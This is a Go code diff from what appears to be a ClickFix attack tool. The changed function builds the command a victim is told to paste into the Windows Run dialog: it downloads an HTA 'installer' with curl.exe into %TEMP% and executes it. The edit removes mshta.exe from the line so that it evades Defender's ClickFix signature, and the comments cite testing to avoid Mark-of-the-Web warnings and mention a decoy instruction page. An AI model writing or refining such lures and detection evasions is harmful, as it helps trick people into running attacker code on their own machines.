@@ -311,14 +311,18 @@ func isMSI(magic []byte) bool {
 
 // installCommand is the single line the Target pastes. It fetches the Persona
 // installer with curl.exe — one of the fetchers the Windows 10 battery
-// validated as MOTW-free (evidence-win10-20261211-01.md) — and hands it to
-// mshta.exe. bitsadmin is excluded: the battery disqualified it. The Win+R
-// Run dialog does not interpret shell chaining itself, so cmd.exe /c is
-// required for the fetch && launch chain (measured on Windows 10, issue #22).
+// validated as MOTW-free (evidence-win10-20261211-01.md) — and launches the
+// downloaded HTA through its file association. bitsadmin is excluded: the
+// battery disqualified it. The Win+R Run dialog does not interpret shell
+// chaining itself, so cmd.exe /c is required for the fetch && launch chain
+// (measured on Windows 10, issue #22). The launch names only the downloaded
+// .hta file, not mshta.exe, because Defender's ClickFix command-line signature
+// (measured on Windows 11, issue #23) blocks cmd.exe /c lines carrying both
+// curl.exe and mshta.exe.
 func installCommand(base, installerFile string) string {
 	path := "%TEMP%\\" + installerFile
 	return "cmd.exe /c curl.exe -fsSL -o \"" + path + "\" \"" + base + "/" + installerFile +
-		"\" && start \"\" mshta.exe \"" + path + "\""
+		"\" && start \"\" \"" + path + "\""
 }
 
 // decoyPage renders the Decoy: persona-branded instructions with a one-click
